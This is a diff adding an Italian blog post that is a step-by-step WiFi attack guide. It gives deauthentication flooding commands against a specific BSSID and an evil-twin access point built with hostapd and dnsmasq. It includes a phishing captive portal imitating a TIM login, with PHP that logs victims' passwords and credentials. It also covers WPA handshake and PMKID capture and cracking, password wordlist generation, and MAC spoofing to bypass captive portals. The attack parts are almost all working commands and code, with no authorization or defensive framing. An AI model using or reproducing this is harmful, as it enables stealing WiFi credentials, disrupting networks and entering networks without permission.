@@ -1,0 +1,424 @@
+---
+title: 'Penetration Testing Wifi'
+description: 'Guida approfondita sulle metodologie ed i tool da usare per fare penetration testing nelle reti wifi'
+pubDate: '2026-01-31'
+heroImage: '../../assets/blog-placeholder-3.jpg'
+---
+import Terminal from '../../components/Terminal.astro';
+
+### Per stoppare le interfaccie e i servizi che usano la rete wifi si dewve usare
+
+
+<Terminal>
+sudo systemctl stop NetworkManager
+</Terminal>
+
+<Terminal>
+sudo systemctl stop wpa_supplicant.service
+</Terminal>
+
+<Terminal>
+sudo airmon-ng check kill
+</Terminal>
+
+### Per vedere tutte  le interfaccie e controllare il loro risultato si usa:
+
+<Terminal>
+iwconfig
+</Terminal>
+
+<Terminal>
+ifconfig
+</Terminal>
+
+<Terminal>
+ip addr
+</Terminal>
+### Per mettere la wlan in monitor mode o metterla in monitor mode in un canale specifico si puo usare:
+
+<Terminal>
+sudo airmon-ng start wlan0
+</Terminal>
+
+<Terminal>
+sudo airmon-ng start wlan0 6 # Jammer Le deauth in WPA3 SAE non funzionano
+</Terminal>
+
+<Terminal>
+sudo aireplay-ng -0 10 -a B8:D5:26:2E:29:59 wlan0 -> solo 10 pacchetti
+</Terminal>
+
+<Terminal>
+sudo aireplay-ng -0 0 -a B8:D5:26:2E:29:59 wlan0 -> pacchetti infiniti
+</Terminal>
+----------------------------------------------------------------------------------------------------------------------------------------------------------------------
+## Fake AP
+### Impostazioni della rete
+
+<Terminal>
+sudo ip link set wlan1 down # wlan ap down
+</Terminal>
+
+<Terminal>
+sudo ip addr add 10.0.0.1/24 dev wlan1 # wlan ap nella sotto rete 10.0.0.1/24
+</Terminal>
+
+<Terminal>
+sudo ip link set wlan1 up # wlan ap up
+</Terminal>
+
+<Terminal>
+ip addr show wlan1 # Per certificare la modifica avvenuta
+</Terminal>
+
+### File di configurazione di hostapd per creare l'AP effettivo
+
+
+<Terminal>
+sudo nano /etc/hostapd/tim.conf # Il file di configurazione
+</Terminal>
+
+#### Un esempio di file
+
+<Terminal>
+interface=wlan1
+driver=nl80211
+ssid=Pippo-WiFi
+channel=6
+hw_mode=g
+auth_algs=1
+wpa=2
+wpa_key_mgmt=WPA-PSK
+rsn_pairwise=CCMP
+wpa_passphrase=qualsiasipassword
+</Terminal>
+
+#### File di esempio senza protezione wpa
+
+<Terminal>
+interface=wlan1
+driver=nl80211
+ssid=Pippo-WiFi
+channel=6
+hw_mode=g
+auth_algs=1
+</Terminal>
+
+<Terminal>
+sudo hostapd /etc/hostapd/tim.conf # Avvio dell'AP
+</Terminal>
+
+### File di configurazione di dnsmasq per impostare i dns dell'ap
+
+<Terminal>
+sudo nano /etc/dnsmasq.conf # Il file di configurazione
+</Terminal>
+
+#### Un esempio di file
+
+<Terminal>
+....
+interface=wlan1
+dhcp-range=10.0.0.10,10.0.0.250,12h
+address=/#/10.0.0.1
+dhcp-option=3,10.0.0.1
+dhcp-option=6,10.0.0.1
+</Terminal>
+
+<Terminal>
+sudo dnsmasq -C /etc/dnsmasq.conf -d # Avvio di dnsmasq
+</Terminal>
+
+### Creazione del captive portal
+
+<Terminal>
+mkdir /tmp/phishing
+</Terminal>
+
+<Terminal>
+nano /tmp/phishing/index.html 
+</Terminal>
+
+#### Un esempio di file
+
+```html
+<!DOCTYPE html>
+<html lang="it">
+<head>
+    <meta charset="UTF-8">
+    <title>Accesso WiFi TIM</title>
+</head>
+<body>
+    <h2>Accesso WiFi TIM</h2>
+    <p>Per continuare a navigare inserisci la password del WiFi.</p>
+    <form method="POST" action="cattura.php">
+        <input type="password" name="password" placeholder="Password WiFi">
+        <input type="submit" value="Accedi">
+    </form>
+</body>
+</html>
+```
+
+<Terminal>
+nano /tmp/phishing/cattura.php 
+</Terminal>
+
+#### Un esempio di file
+
+```php
+<?php
+$password = $_POST['password'] ?? '';
+error_log("Password catturata: " . $password);
+
+echo "<h2>Connessione...</h2>";
+sleep(2);
+header("Location: http://1.1.1.1");
+exit;
+?>
+```
+
+#### Un esempio più complesso
+
+```php
+<?php
+
+header('Content-Type: text/plain; charset=utf-8');
+
+  
+
+if ($_SERVER["REQUEST_METHOD"] == "POST") {
+
+  
+
+    $username = $_POST['username'] ?? 'N/A';
+
+    $password = $_POST['password'] ?? 'N/A';
+
+  
+
+    $data_to_save = "[" . date("Y-m-d H:i:s") . "] "
+
+                  . "IP: " . ($_SERVER['REMOTE_ADDR'] ?? 'Unknown IP') . " | "
+
+                  . "User: " . $username . " | "
+
+                  . "Pass: " . $password . "\n";
+
+    $file_path = 'result.txt';
+
+    $result = file_put_contents($file_path, $data_to_save, FILE_APPEND | LOCK_EX);
+
+    if ($result !== false) {
+
+        error_log("Credenziali salvate con successo: $username");
+
+        header("Location: /page.html");
+
+        exit();
+
+    } else {
+
+        error_log("ERRORE: Impossibile scrivere sul file $file_path.");
+
+        echo "Si è verificato un errore durante il salvataggio dei dati.";
+
+    }
+
+} else {
+
+    echo "Accesso non consentito.";
+
+}
+
+?>
+```
+
+<Terminal>
+cd /tmp/phishing
+</Terminal>
+
+<Terminal>
+sudo php -S 0.0.0.0:80 # Server con pagina di captive portal
+</Terminal>
+### Impostazioni firewall
+
+
+<Terminal>
+sudo sysctl -w net.ipv4.ip_forward=1 # Permette al PC di inoltrare traffico tra interfacce
+</Terminal>
+
+<Terminal>
+sudo iptables -t nat -A POSTROUTING -o eth0 -j MASQUERADE # Per dare internet al dispositivo supponendo che eth0 sia l’interfaccia collegata a Internet e wlan1 quella dell’AP
+</Terminal>
+
+<Terminal>
+sudo iptables -t nat -A PREROUTING -i wlan1 -p tcp --dport 80 -j DNAT --to-destination 10.0.0.1:80 # Forewarding http
+</Terminal>
+
+<Terminal>
+sudo iptables -t nat -A PREROUTING -i wlan1 -p tcp --dport 443 -j REDIRECT --to-port 80 # Forewarding https
+</Terminal>
+#### Input (client → AP)
+
+<Terminal>
+sudo iptables -A INPUT -i wlan1 -p udp --dport 53 -j ACCEPT
+</Terminal>
+
+<Terminal>
+sudo iptables -A INPUT -i wlan1 -p tcp --dport 53 -j ACCEPT
+</Terminal>
+#### Forward (client → Internet DNS)
+
+<Terminal>
+sudo iptables -A FORWARD -i wlan1 -p udp --dport 53 -j ACCEPT
+</Terminal>
+
+<Terminal>
+sudo iptables -A FORWARD -i wlan1 -p tcp --dport 53 -j ACCEPT
+</Terminal>
+
+<Terminal>
+sudo iptables -A FORWARD -i wlan1 -j DROP # forza il redirect verso il portal prima che il client possa navigare
+</Terminal>
+#### Il server del portal deve poter rispondere
+
+<Terminal>
+sudo iptables -A INPUT -i wlan1 -p tcp --dport 80 -j ACCEPT
+</Terminal>
+
+<Terminal>
+sudo iptables -A INPUT -i wlan1 -p tcp --dport 443 -j ACCEPT
+</Terminal>
+### Verificare che i pacchetti arrivano
+
+<Terminal>
+sudo tcpdump -i wlan0 udp port 67 or udp port 68
+</Terminal>
+
+Se NetworkManager continua prendere possesso della scheda anche se in stop
+
+---------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+## Cracking Handshake e PMKID
+### Individuazione delle reti wifi
+
+<Terminal>
+sudo airodump-ng wlan1 # dopo che wlan1 è in monitor mode
+</Terminal>
+### Sniffing
+
+<Terminal>
+sudo airodump-ng -c Canale_della_rete --bssid bssid_della_rete -w nome_della_rete -cap nome_file_di_salvataggio
+</Terminal>
+
+<Terminal>
+sudo hcxdumptool -i wlan0mon -o pmkid.pcapng --enable_status=15
+</Terminal>
+### Verifica che un handshake sia stato catturato
+
+<Terminal>
+aircrack-ng handshake.cap
+</Terminal>
+
+<Terminal>
+hcxpcapngtool -i handshake.cap --info
+</Terminal>
+### Estrazione PMKID
+
+
+<Terminal>
+hcxpcapngtool -o pmkid.hash nome_file_di_salvataggio.cap
+</Terminal>
+### Cracking offline
+
+
+<Terminal>
+hashcat -m 16800 pmkid.hash wordlist.txt
+</Terminal>
+
+#### In alternativa è possibile usare sempre aircrack
+### Cracking aircrack
+
+<Terminal>
+sudo aircrack-ng pcap_file -w wordlist
+</Terminal>
+--------
+## Generazione wordlist con cook
+### Installazione
+
+<Terminal>
+go install -v github.com/glitchedgitz/cook/v2/cmd/cook@latest
+</Terminal>
+
+<Terminal>
+echo 'export PATH=$PATH:PATH:$HOME/go/bin' >> ~/.zshrc # o .bashrc
+</Terminal>
+
+<Terminal>
+source ~/.zshrc # o .bashrc
+</Terminal>
+### Uso
+<Terminal>
+cook add list_name=parola,parola,parola in lists# Per aggiungere parole alla lista che verrà usata per generare la wordlist
+</Terminal>
+
+<Terminal>
+cook list_name # Per visualizzare se tutte le parole sono state inserite
+</Terminal>
+Può essere creata una lista di parole, una lista di separatori e una lista di caratteri speciali senza problemi
+<Terminal>
+cook add special_char=\!\,\$... in lists # si puo usare \ se i caratteri speciali fanno escape bash e quindi il comando non va a buon fine
+</Terminal>
+
+<Terminal>
+cook list_name list_name list_name special_char -sep separator -m leet[0],title,reverse,samrt -m unique > wordlist.txt
+</Terminal>
+
+- list_name è stata scritta 3 volte per avere 3 combinazioni della lista di parole
+- special_char è stato inserito come lista e quindi verra messo in combinazione con le 3 liste di parole
+- La lista separator è stata inserita come separatore per dire al programma che quei caratti devono essere usati come separatori e non in combinazione
+- Delle opzioni date in input leet[0] permette di creare parole in codice leet per come password e unique permette di non avere doppioni di password, quindi ogni password nella wordlist sarà univoca
+- ---
+## MAC Spoofing Captive Portal Bypass
+
+Questo attacco si basa sul presupposto che certi captive portal, per non richiedere la password costantemente permettono di navigare senza problemi ai mac address gia conosciuti, quindi lo scopo è spoofare il proprio mac con uno di un utente già autenticato alla rete con il captive portal.
+
+<Terminal>
+ip addr # Per vedere tutte le interfacce
+</Terminal>
+
+<Terminal>
+sudo systemctl stop NetworkManager #Per stoppare il NetwrkManager
+</Terminal>
+
+<Terminal>
+sudo airmon-ng check kill #Chiudere ogni servizio di rete
+</Terminal>
+
+<Terminal>
+sudo ip link set wlan0 down # Per spegnere la scheda di rete
+</Terminal>
+
+<Terminal>
+sudo macchanger -m new_mac wlan0 # Per cambaire il mac alla wlan0
+</Terminal>
+
+<Terminal>
+sudo ip link set wlan0 up # Per riaccendere la cheda di rete
+</Terminal>
+
+<Terminal>
+sudo systemctl start NetworkManager # Per riattivare il NetworkManager
+</Terminal>
+
+<Terminal>
+ping 8.8.8.8 # Per vedere se si riesce a navigare (il fatto che il protocollo icmp sia permesso non certifica che l'http sia permesso quindi in caso affermativo visitare comunque una pagina web o fare un curl). Se risposta positiva allora captive portal bypass
+</Terminal>
+-----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+
+
+# Tips
+
+Se si possiede una rete è possibile fare scanning dei dispositivi con tool come
+
+- **Nmap**
+- **Autorecon**, permetti di fare scanzioni come nmap ma piu approfondite e in automatico
